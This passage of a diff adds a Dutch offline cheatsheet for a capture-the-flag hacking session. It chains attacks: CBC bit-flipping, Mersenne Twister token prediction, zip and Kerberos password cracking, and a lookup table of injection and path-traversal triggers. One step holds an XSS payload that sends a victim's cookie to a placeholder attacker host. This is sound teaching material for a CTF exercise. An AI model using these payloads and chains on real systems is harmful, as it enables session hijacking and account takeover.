+<li><b>Vind de positie</b> van de tekst die je wilt veranderen in de plaintext (bijv. de <code>u</code> van <code>user</code>). Bepaal in welk plaintext-blok die byte valt.</li>
+<li><b>Flip in het vorige ciphertext-blok</b> (of de IV als het het eerste blok is). <code>C_prev[i] ^= ord('u') ^ ord('a')</code> verandert positie i van <code>user</code>→<code>aser</code>; herhaal per byte tot <code>admin</code>. <i>Waarom:</i> bij CBC is <code>P_j = D(C_j) XOR C_{j-1}</code>, dus een XOR op <code>C_{j-1}</code> gaat recht door naar <code>P_j</code>.</li>
+<li><b>Accepteer dat het vorige blok verminkt raakt;</b> als dat een onbelangrijk veld is, geen probleem.</li>
+<li><b>Stuur de aangepaste cookie.</b> <b>Output:</b> admin → flag.</li>
+</ol>
+<p><b>De keten:</b> onbeschermde CBC (geen MAC) → gericht bit-flippen → rol opgewaardeerd → flag. Les: zonder authenticatie (MAC/GCM) is CBC te manipuleren.</p></div>
+
+<div class="card"><h3>Combinatie — Mersenne-token voorspellen (randcrack) → sessie kapen → flag</h3>
+<p><b>Wat je ziet:</b> een site geeft bij elke actie een "random" token/resetcode uit Python's <code>random</code>; je kunt veel tokens opvragen.</p>
+<ol class="steps">
+<li><b>Verzamel outputs.</b> Vraag genoeg tokens op tot je 624 opeenvolgende 32-bit waarden hebt (dat is de volledige interne staat van de Mersenne Twister).</li>
+<li><b>Voed ze aan randcrack.</b> <code>rc = RandCrack(); for w in words: rc.submit(w)</code>. <i>Waarom een keten:</i> met de herstelde staat kun je de <i>volgende</i> token voorspellen die bij een slachtoffer hoort.</li>
+<li><b>Voorspel het doel-token</b> (bijv. de admin-wachtwoordresetcode) en gebruik het. <b>Output:</b> accountovername → flag.</li>
+</ol>
+<pre><code>from randcrack import RandCrack
+rc = RandCrack()
+for w in observed_32bit_words[:624]:
+    rc.submit(w)
+print(rc.predict_getrandbits(32))   # de volgende waarde</code></pre>
+<p><b>De keten:</b> veel tokens → interne PRNG-staat → voorspelde toekomstige token → kaping → flag.</p></div>
+
+<div class="card"><h3>Combinatie — Gestolen cookie via XSS → admin-panel → flag (web → web)</h3>
+<p><b>Wat je ziet:</b> een pagina met een stored/reflected XSS, en een "admin bot" die de pagina bezoekt; de flag staat op <code>/admin</code>.</p>
+<ol class="steps">
+<li><b>Vind het injectiepunt</b> (comment-veld, zoekparameter) dat je HTML/JS laat uitvoeren (zie topic 9, XSS).</li>
+<li><b>Injecteer een payload die de cookie wegstuurt:</b> <code>&lt;script&gt;new Image().src='http://JOU/?c='+document.cookie&lt;/script&gt;</code>. <i>Waarom een keten:</i> jij hebt geen admin-cookie, maar de bot wel; je laat de bot hem naar jou lekken.</li>
+<li><b>Wacht tot de admin-bot de pagina laadt</b> en vang de cookie op je eigen listener op.</li>
+<li><b>Zet de cookie in je eigen browser en open <code>/admin</code>.</b> <b>Output:</b> de flag. (In een offline variant speel je de bot zelf na met een lokaal script.)</li>
+</ol>
+<p><b>De keten:</b> XSS → admin-cookie gelekt → sessie overgenomen → admin-pagina → flag.</p></div>
+
+<div class="card"><h3>Combinatie — ZIP-wachtwoord kraken → binnenbestand → encodinglagen → flag</h3>
+<p><b>Wat je ziet:</b> een met wachtwoord beveiligde <code>.zip</code> (of een los bestand met een hash ernaast) en geen duidelijk wachtwoord.</p>
+<ol class="steps">
+<li><b>Haal de hash uit de zip</b> met <code>zip2john archief.zip &gt; hash.txt</code>. <i>Waarom:</i> john/hashcat kraakt de hash, niet de zip direct.</li>
+<li><b>Kraak met een woordenlijst.</b> <code>john --wordlist=rockyou.txt hash.txt</code>. <b>Output:</b> het zip-wachtwoord, bijv. <code>letmein</code>.</li>
+<li><b>Pak uit en onderzoek het binnenbestand.</b> Vaak zit er nóg een laag in (base64-tekstbestand, een afbeelding met strings, een tweede archief). Pel door (zie de encoding-combinatie bovenaan). <b>Output:</b> <code>cns{...}</code>.</li>
+</ol>
+<p><b>De keten:</b> zip → hash → gekraakt wachtwoord → binnenbestand → encoding/stego → flag.</p></div>
+
+<div class="card"><h3>Combinatie — Kerberos/KDC-ticket onderscheppen → offline kraken → service-toegang → flag</h3>
+<p><b>Wat je ziet:</b> een pcap met Kerberos-verkeer (of losse tickets), waarin een deel versleuteld is met een sleutel die van een <i>gebruikerswachtwoord</i> is afgeleid.</p>
+<ol class="steps">
+<li><b>Herken de structuur (topic 7).</b> De client vraagt bij de KDC een ticket; een deel van de AS-REP is versleuteld met <code>key = string2key(wachtwoord)</code>. <i>Waarom een keten:</i> dat versleutelde deel is een offline kraak-orakel voor het wachtwoord.</li>
+<li><b>Haal het versleutelde blok eruit</b> en zet het in het john/hashcat-formaat (AS-REP roasting). <b>Output:</b> een <code>$krb5...$</code>-string.</li>
+<li><b>Kraak offline tegen de woordenlijst.</b> <b>Output:</b> het gebruikerswachtwoord.</li>
+<li><b>Gebruik het ticket/wachtwoord</b> om de beschermde service aan te spreken die de opgave noemt. <b>Output:</b> de flag.</li>
+</ol>
+<p><b>De keten:</b> onderschept ticket → wachtwoord-hash → gekraakt wachtwoord → service-toegang → flag. Les: de veiligheid van Kerberos leunt op sterke gebruikerswachtwoorden.</p></div>
+
+<div class="card"><h3>Combinatie — Detached PGP-handtekening → vind het echte bestand → flag (signatures → integriteit)</h3>
+<p><b>Wat je ziet:</b> meerdere versies van een bestand (bijv. <code>update_a.bin … update_d.bin</code>), één losse <code>.sig</code> en een publieke sleutel. Eén bestand is echt; de rest is gesaboteerd.</p>
+<ol class="steps">
+<li><b>Importeer de publieke sleutel</b> en begrijp dat de <code>.sig</code> maar bij één exact bestand hoort (zie topic 6/9, detached signatures). <i>Waarom een keten:</i> de handtekening wijst je naar het enige niet-geknoeide bestand.</li>
+<li><b>Verifieer elk kandidaat-bestand</b> tegen de handtekening: <code>gpg --verify update_x.bin.sig update_x.bin</code>. Alleen het echte geeft "Good signature". <b>Output:</b> bijv. <code>update_c.bin: Good signature</code>.</li>
+<li><b>Open/draai alleen het geverifieerde bestand</b> (de andere zijn de valstrik). <b>Output:</b> <code>cns{...}</code> erin.</li>
+</ol>
+<pre><code>for f in update_*.bin; do
+  gpg --verify "$f.sig" "$f" 2&gt;&amp;1 | grep -q Good &amp;&amp; echo "ECHT: $f"
+done</code></pre>
+<p><b>De keten:</b> handtekening → identificeer onvervalst bestand → flag. Les: een handtekening bewijst integriteit én herkomst.</p></div>
+
+<div class="card"><h3>tshark / Wireshark — snelreferentie voor pcap-ketens</h3>
+<pre><code>tshark -r cap.pcapng -q -z conv,tcp                   # welke TCP-conversaties?
+tshark -r cap.pcapng -d tcp.port==50002,rtsp -Y rtsp  # niet-standaardpoort als protocol X decoden
+tshark -r cap.pcapng -Y http -T fields -e http.request.full_uri -e http.response.code
+tshark -r cap.pcapng -q -z follow,tcp,ascii,0         # "Follow TCP stream"
+tshark -r cap.pcapng --export-objects http,/tmp/out/  # verstuurde bestanden uitpakken</code></pre>
+<p class="tag">In Wireshark zelf: rechtsklik pakket → <b>Decode As…</b> (voor niet-standaardpoorten), <b>Follow → TCP/HTTP Stream</b>, of <b>File → Export Objects</b>.</p></div>
+</section>
+
+<!-- ===== SNELGIDS ===== -->
+<section class="topic" id="tguide" data-title="Snelgids (Ctrl+F)">
+<h2>Snelgids — zoek wat je in de opgave ziet → tab</h2>
+<p class="tag">Of gebruik gewoon de zoekbalk bovenaan (zoekt over ALLE tabs tegelijk).</p>
+<div class="card"><table>
+<tr><th>Wat je ziet in de opgave</th><th>Tab / aanpak</th></tr>
+<tr><td>twee berichten, zelfde sleutel/nonce, één bekend</td><td>1 · two-time pad (XOR)</td></tr>
+<tr><td>Salsa20/ChaCha20, nonce vooraan, "pay Bob"</td><td>1 · nonce-reuse malleability</td></tr>
+<tr><td>"seeded with time", LCG, Mersenne, LFSR</td><td>1 · PRNG state recovery</td></tr>
+<tr><td>Caesar/Vigenère/substitutie/ROT</td><td>1 · klassieke ciphers</td></tr>
+<tr><td>DES/AES, "standardised keys", hex message</td><td>2 · zwakke sleutel brute</td></tr>
+<tr><td>dubbele encryptie, kleine (20-bit) sleutels</td><td>2 · meet-in-the-middle</td></tr>
+<tr><td>CBC + "padding error"/ander gedrag</td><td>2 · padding oracle</td></tr>
+<tr><td>gelijke 16-byte blokken / ECB-penguin</td><td>2 · ECB cut-and-paste / byte-at-a-time</td></tr>
+<tr><td>role=user in cookie, CBC</td><td>2 · CBC bit-flipping</td></tr>
+<tr><td>broncode van een "hash" gegeven</td><td>3 · omkeren</td></tr>
+<tr><td>"not enough space" / afgekapte fingerprint</td><td>3 · birthday collision</td></tr>
+<tr><td>voorspel de "volgende code"</td><td>3 · hash chain (raw bytes!)</td></tr>
+<tr><td>pcap met login/camera, non-standaardpoort</td><td>3/4 · Decode As + digest/basic-auth</td></tr>
+<tr><td>H(secret‖m) + extra data toevoegen</td><td>3/4 · length extension</td></tr>
+<tr><td>HMAC-SHA256, "reuse the signature", JSON</td><td>4 · parsing-mismatch (dubbele keys)</td></tr>
+<tr><td>header.payload.signature (3 base64-delen)</td><td>4 · JWT (alg:none)</td></tr>
+<tr><td>bcrypt/argon2/pbkdf2 hash</td><td>4 · wachtwoordopslag + kraken</td></tr>
+<tr><td>RSA e=3, c kort</td><td>5 · cube root</td></tr>
+<tr><td>RSA zelfde m, meerdere n, zelfde e</td><td>5 · Håstad (CRT)</td></tr>
+<tr><td>RSA één n, twee e</td><td>5 · common modulus</td></tr>
+<tr><td>RSA e bijna zo groot als n</td><td>5 · Wiener</td></tr>
+<tr><td>RSA "test number sieves" / factor n</td><td>5 · factoriseren (Fermat/rho/p-1/factordb)</td></tr>
+<tr><td>meerdere RSA-n</td><td>5 · gcd (gedeelde priem)</td></tr>
+<tr><td>ElGamal zelfde c1 twee keer</td><td>6 · nonce-reuse</td></tr>
+<tr><td>ElGamal/DH klein p of smooth p−1</td><td>6/7 · discrete log (BSGS/Pohlig-Hellman)</td></tr>
+<tr><td>DSA/ECDSA, twee signatures zelfde r</td><td>6 · k & x herleiden</td></tr>
+<tr><td>open key-directory, "send to &lt;name&gt;"</td><td>7 · registreer eigen key</td></tr>
+<tr><td>Needham-Schroeder / Kerberos / DH-MITM</td><td>7 · protocol-zwaktes</td></tr>
+<tr><td>pcap met EAPOL/802.11 + wordlist</td><td>8 · WPA2 handshake</td></tr>
+<tr><td>"PMKID"/"WPS"/"WEP"/"802.1X"</td><td>8 · bijhorende Wi-Fi-aanval</td></tr>
+<tr><td>?user_id= / /account/N</td><td>8 · IDOR / privesc</td></tr>
+<tr><td>pcap TLS, klein certificaat</td><td>9 · factoriseer cert → decrypt</td></tr>
+<tr><td>"heartbeat"/"heartbleed"/echo-back</td><td>9 · Heartbleed</td></tr>
+<tr><td>pcap SSH, "32-bit exponent"</td><td>9 · discrete log (BSGS)</td></tr>
+<tr><td>"SSLv3/POODLE/FREAK/Logjam/DROWN/CRIME"</td><td>9 · TLS-zwaktes</td></tr>
+<tr><td>/search?q=, flag in database</td><td>9 · SQL-injectie</td></tr>
+<tr><td>{{7*7}} / ; id / ../etc/passwd / $ne</td><td>9 · SSTI / cmd-inj / path-trav / NoSQL</td></tr>
+<tr><td>input terug in HTML, cookie stelen</td><td>9 · XSS</td></tr>
+<tr><td>403 "DROP", /knock/&lt;port&gt;</td><td>9 · port knocking</td></tr>
+<tr><td>.asc/.gpg, "trust", "fingerprint"</td><td>9 · Web of Trust</td></tr>
+<tr><td>losse .sig-bestanden, "tampered"</td><td>9 · detached signatures</td></tr>
+<tr><td>"AH"/"ESP"/"IKE"/"SPI"/"tunnel mode"</td><td>9 · IPsec</td></tr>
+<tr><td>"firewall types"/"SYN flood"/"DDoS"/"S/MIME"</td><td>9 · firewalls/DDoS/S-MIME</td></tr>
+<tr><td>custom "machine"/rotoren/"Enigma"</td><td>Rotor/Enigma-tab</td></tr>
+<tr><td>onherkenbare blob (hex? eindigt op ==?)</td><td>Encodings-tab</td></tr>
+<tr><td>resultaat is GEEN cns{...}</td><td>Meerstaps-tab · je zit in een tussenstap</td></tr>
+</table></div>
+</section>
+
+<footer style="max-width:1000px;margin:24px auto;padding:14px;color:var(--mut);font:.8rem system-ui,sans-serif;border-top:1px solid var(--line)">
+CNS Hacking Session 3 — diepe offline-cheatsheet. De vijf advanced-flags zijn echt opgelost op de meegeleverde bestanden. Regels: geen AI/zoekmachines/communicatie tijdens de sessie — sla deze pagina vooraf op.
+</footer>
+</main>
+<script>
+(function(){
+  var secs = Array.prototype.slice.call(document.querySelectorAll('section.topic'));
+  var tabs = document.getElementById('tabs');
+  var q = document.getElementById('q');
+  var allBtn = document.createElement('button');
+  allBtn.textContent = 'Alles'; allBtn.dataset.target = '__all__'; tabs.appendChild(allBtn);
+  secs.forEach(function(s){
+    var b = document.createElement('button');
+    b.textContent = s.dataset.title; b.dataset.target = s.id; tabs.appendChild(b);
+  });
+  function setActive(btn){ Array.prototype.forEach.call(tabs.children,function(c){c.classList.remove('active');}); if(btn) btn.classList.add('active'); }
+  function showOnly(id){ secs.forEach(function(s){ s.classList.toggle('show', id==='__all__' || s.id===id); }); window.scrollTo(0,0); }
+  tabs.addEventListener('click', function(e){
+    if(e.target.tagName!=='BUTTON') return;
+    q.value='';
+    secs.forEach(function(s){ Array.prototype.forEach.call(s.querySelectorAll('.card'),function(c){c.classList.remove('hide');}); });
+    setActive(e.target); showOnly(e.target.dataset.target);
+  });
+  setActive(tabs.children[1]); showOnly(secs[0].id);
+  q.addEventListener('input', function(){
+    var t = q.value.toLowerCase().trim();
+    if(!t){
+      secs.forEach(function(s){ Array.prototype.forEach.call(s.querySelectorAll('.card'),function(c){c.classList.remove('hide');}); });
+      var a = tabs.querySelector('button.active'); showOnly(a? a.dataset.target : secs[0].id); return;
+    }
+    setActive(null);
+    secs.forEach(function(s){
+      var any=false;
+      Array.prototype.forEach.call(s.querySelectorAll('.card'),function(c){
+        var hit = c.textContent.toLowerCase().indexOf(t)>-1;
+        c.classList.toggle('hide', !hit); if(hit) any=true;
+      });
+      s.classList.toggle('show', any);
+    });
+  });
+})();
+</script>
+</body></html>
